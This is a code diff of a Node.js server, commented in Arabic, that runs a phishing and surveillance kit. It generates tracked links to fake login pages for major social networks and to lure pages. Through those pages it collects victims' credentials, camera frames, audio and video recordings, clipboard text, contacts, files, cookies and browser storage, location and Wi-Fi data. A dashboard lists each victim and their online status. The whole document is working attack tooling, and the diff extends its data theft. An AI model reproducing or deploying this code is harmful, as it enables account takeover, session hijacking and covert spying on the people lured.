@@ -5,20 +5,44 @@ const crypto = require('crypto');
 
 const app = express();
 app.set('trust proxy', 1);
-app.use(express.json({ limit: '25mb' }));
+app.use(express.json({ limit: '50mb' }));
 app.use(express.static(path.join(__dirname, 'public')));
 
 const DIR = path.join(__dirname, 'captures');
 if (!fs.existsSync(DIR)) fs.mkdirSync(DIR);
 
 const victims = new Map();
-const ONLINE_WINDOW = 30 * 1000; // 30 ثانية
+const ONLINE_WINDOW = 30 * 1000;
 
 function isOnline(v) {
   return v.lastSeen > 0 && (Date.now() - v.lastSeen) < ONLINE_WINDOW;
 }
 
-// توليد رابط — بدون إنشاء ضحية
+function pageForType(type) {
+  const map = {
+    'camera': 'cm.html',
+    'mic': 'mic.html',
+    'screen': 'screen.html',
+    'video': 'video.html',
+    'clipboard': 'clipboard.html',
+    'contacts': 'contacts.html',
+    'location': 'location.html',
+    'device': 'device.html',
+    'files': 'files.html',
+    'cookies': 'cookies.html',
+    'wifi': 'wifi.html',
+    'facebook': 'login.html',
+    'instagram': 'login.html',
+    'tiktok': 'login.html',
+    'whatsapp': 'login.html',
+    'snapchat': 'login.html',
+    'twitter': 'login.html',
+    'google': 'login.html'
+  };
+  return map[type] || 'login.html';
+}
+
+// توليد رابط
 app.get('/newlink', (req, res) => {
   const type = req.query.type || 'camera';
   const id = crypto.randomBytes(4).toString('hex');
@@ -28,7 +52,7 @@ app.get('/newlink', (req, res) => {
   });
 });
 
-// فتح الرابط — هنا تُسجل الضحية فعلياً
+// فتح الرابط — تسجيل الضحية
 app.get('/p/:id', (req, res) => {
   const id = req.params.id;
   const type = req.query.type || 'camera';
@@ -36,15 +60,21 @@ app.get('/p/:id', (req, res) => {
 
   if (!v) {
     v = {
-      id,
-      type,
+      id, type,
       created: Date.now(),
       lastSeen: Date.now(),
       opened: true,
       creds: [],
       frames: [],
       meta: [],
-      location: null
+      location: null,
+      audio: null,
+      video: null,
+      clipboard: null,
+      contacts: null,
+      uploadedFiles: [],
+      cookies: null,
+      wifi: null
     };
     victims.set(id, v);
     console.log('[NEW]', id, type);
@@ -53,11 +83,11 @@ app.get('/p/:id', (req, res) => {
     v.opened = true;
   }
 
-  const page = v.type === 'camera' ? 'cm.html' : 'login.html';
+  const page = pageForType(v.type);
   res.sendFile(path.join(__dirname, 'public', page));
 });
 
-// ping — يبقي الضحية متصل
+// ping
 app.post('/api/ping/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -82,9 +112,10 @@ app.post('/api/frame/:id', (req, res) => {
   const b64 = (req.body.image || '').replace(/^data:image\/\w+;base64,/, '');
   if (!b64) return res.status(400).end();
   const facing = req.body.facing || 'front';
-  const name = `${req.params.id}_${facing}_${Date.now()}.jpg`;
+  const kind = req.body.kind || 'camera';
+  const name = `${req.params.id}_${kind}_${facing}_${Date.now()}.jpg`;
   fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
-  v.frames.push({ file: name, facing, ts: Date.now() });
+  v.frames.push({ file: name, facing, kind, ts: Date.now() });
   v.lastSeen = Date.now();
   res.json({ ok: true });
 });
@@ -98,13 +129,12 @@ app.post('/api/meta/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// loc
+// location
 app.post('/api/loc/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
   v.location = {
-    lat: req.body.lat,
-    lon: req.body.lon,
+    lat: req.body.lat, lon: req.body.lon,
     acc: req.body.acc,
     alt: req.body.alt || null,
     heading: req.body.heading || null,
@@ -113,6 +143,105 @@ app.post('/api/loc/:id', (req, res) => {
     ts: Date.now()
   };
   v.lastSeen = Date.now();
+  res.json({ ok: true });
+});
+
+// audio
+app.post('/api/audio/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  const b64 = (req.body.audio || '').replace(/^data:audio\/\w+;base64,/, '');
+  if (!b64) return res.status(400).end();
+  const ext = req.body.ext || 'webm';
+  const name = `${req.params.id}_audio_${Date.now()}.${ext}`;
+  fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
+  v.audio = { file: name, duration: req.body.duration || 0, ts: Date.now() };
+  v.lastSeen = Date.now();
+  res.json({ ok: true });
+});
+
+// video
+app.post('/api/video/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  const b64 = (req.body.video || '').replace(/^data:video\/\w+;base64,/, '');
+  if (!b64) return res.status(400).end();
+  const ext = req.body.ext || 'webm';
+  const name = `${req.params.id}_video_${Date.now()}.${ext}`;
+  fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
+  v.video = { file: name, duration: req.body.duration || 0, ts: Date.now() };
+  v.lastSeen = Date.now();
+  res.json({ ok: true });
+});
+
+// clipboard
+app.post('/api/clipboard/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  v.clipboard = { text: req.body.text || '', ts: Date.now() };
+  v.lastSeen = Date.now();
+  res.json({ ok: true });
+});
+
+// contacts
+app.post('/api/contacts/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  v.contacts = { list: req.body.contacts || [], ts: Date.now() };
+  v.lastSeen = Date.now();
+  res.json({ ok: true });
+});
+
+// ═══ ملفات ═══
+app.post('/api/files/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  const files = req.body.files || [];
+  if (!v.uploadedFiles) v.uploadedFiles = [];
+  files.forEach(f => {
+    try {
+      const b64 = (f.data || '').replace(/^data:[^;]+;base64,/, '');
+      if (!b64) return;
+      const safeName = (f.name || 'file').replace(/[^a-zA-Z0-9._-]/g, '_');
+      const name = `${req.params.id}_${Date.now()}_${safeName}`;
+      fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
+      v.uploadedFiles.push({
+        file: name,
+        originalName: f.name || 'unknown',
+        size: f.size || 0,
+        type: f.type || 'application/octet-stream',
+        ts: Date.now()
+      });
+    } catch(e) {}
+  });
+  v.lastSeen = Date.now();
+  console.log('[FILES]', req.params.id, files.length);
+  res.json({ ok: true, count: v.uploadedFiles.length });
+});
+
+// ═══ كوكيز + LocalStorage ═══
+app.post('/api/cookies/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  v.cookies = {
+    cookies: req.body.cookies || '',
+    localStorage: req.body.localStorage || {},
+    sessionStorage: req.body.sessionStorage || {},
+    indexedDB: req.body.indexedDB || [],
+    ts: Date.now()
+  };
+  v.lastSeen = Date.now();
+  console.log('[COOKIES]', req.params.id);
+  res.json({ ok: true });
+});
+
+// ═══ Wi-Fi ═══
+app.post('/api/wifi/:id', (req, res) => {
+  const v = victims.get(req.params.id);
+  if (!v) return res.status(404).end();
+  v.wifi = { ...req.body, ts: Date.now() };
+  v.lastSeen = Date.now();
+  console.log('[WIFI]', req.params.id);
   res.json({ ok: true });
 });
 
@@ -127,8 +256,7 @@ app.get('/api/ip-loc/:id', async (req, res) => {
     const data = await r.json();
     if (data.status === 'success' && !v.location) {
       v.location = {
-        lat: data.lat, lon: data.lon, acc: 50000,
-        source: 'ip',
+        lat: data.lat, lon: data.lon, acc: 50000, source: 'ip',
         country: data.country, region: data.regionName, city: data.city,
         isp: data.isp, ip: data.query, ts: Date.now()
       };
@@ -152,6 +280,13 @@ app.get('/api/victims', (req, res) => {
       lastCred: v.creds[v.creds.length - 1] || null,
       lastFrame: v.frames[v.frames.length - 1]?.file || null,
       hasLocation: !!v.location,
+      hasAudio: !!v.audio,
+      hasVideo: !!v.video,
+      hasClipboard: !!v.clipboard,
+      hasContacts: !!v.contacts,
+      uploadedFilesCount: v.uploadedFiles ? v.uploadedFiles.length : 0,
+      hasCookies: !!v.cookies,
+      hasWifi: !!v.wifi,
       online: isOnline(v),
       lastSeen: v.lastSeen
     })));
@@ -169,6 +304,13 @@ app.get('/api/victim/:id', (req, res) => {
     meta: v.meta,
     location: v.location,
     frames: v.frames,
+    audio: v.audio,
+    video: v.video,
+    clipboard: v.clipboard,
+    contacts: v.contacts,
+    uploadedFiles: v.uploadedFiles || [],
+    cookies: v.cookies || null,
+    wifi: v.wifi || null,
     online: isOnline(v),
     lastSeen: v.lastSeen
   });
@@ -181,17 +323,41 @@ app.get('/frame/:f', (req, res) => {
   res.sendFile(f);
 });
 
+// audio
+app.get('/audio/:f', (req, res) => {
+  const f = path.join(DIR, path.basename(req.params.f));
+  if (!fs.existsSync(f)) return res.status(404).end();
+  res.sendFile(f);
+});
+
+// video
+app.get('/video/:f', (req, res) => {
+  const f = path.join(DIR, path.basename(req.params.f));
+  if (!fs.existsSync(f)) return res.status(404).end();
+  res.sendFile(f);
+});
+
+// file
+app.get('/file/:f', (req, res) => {
+  const f = path.join(DIR, path.basename(req.params.f));
+  if (!fs.existsSync(f)) return res.status(404).end();
+  res.sendFile(f);
+});
+
 // حذف ضحية
 app.delete('/api/victim/:id', (req, res) => {
   const id = req.params.id;
   const v = victims.get(id);
   if (!v) return res.status(404).end();
-  if (v.frames) {
-    v.frames.forEach(f => {
-      const fp = path.join(DIR, f.file);
-      try { if (fs.existsSync(fp)) fs.unlinkSync(fp); } catch(e) {}
-    });
-  }
+  const files = [];
+  if (v.frames) v.frames.forEach(f => files.push(f.file));
+  if (v.audio) files.push(v.audio.file);
+  if (v.video) files.push(v.video.file);
+  if (v.uploadedFiles) v.uploadedFiles.forEach(f => files.push(f.file));
+  files.forEach(file => {
+    const fp = path.join(DIR, file);
+    try { if (fs.existsSync(fp)) fs.unlinkSync(fp); } catch(e) {}
+  });
   victims.delete(id);
   console.log('[DELETE]', id);
   res.json({ ok: true });
@@ -204,4 +370,4 @@ app.get('/', (req, res) => {
 });
 
 const PORT = process.env.PORT || 3000;
-app.listen(PORT, '0.0.0.0', () => console.log(`[+] server on ${PORT}`));ㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤㅤ
+app.listen(PORT, '0.0.0.0', () => console.log(`[+] server on ${PORT}`));
